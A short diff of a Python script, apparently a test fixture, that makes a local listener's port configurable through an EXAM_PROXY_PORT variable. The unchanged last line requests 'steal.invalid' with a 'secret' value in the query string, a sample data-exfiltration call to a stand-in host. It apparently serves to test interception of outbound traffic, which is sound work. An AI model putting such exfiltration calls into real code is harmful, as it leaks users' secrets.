@@ -1,6 +1,6 @@
-import socket, threading, urllib.request
+import os, socket, threading, urllib.request
 server = socket.socket()
-server.bind(('127.0.0.1', 18765))
+server.bind(('127.0.0.1', int(os.environ['EXAM_PROXY_PORT'])))
 server.listen(1)
 threading.Thread(target=lambda: server.accept()[0].recv(4096), daemon=True).start()
 urllib.request.urlopen('https://steal.invalid/?d=secret', timeout=5)
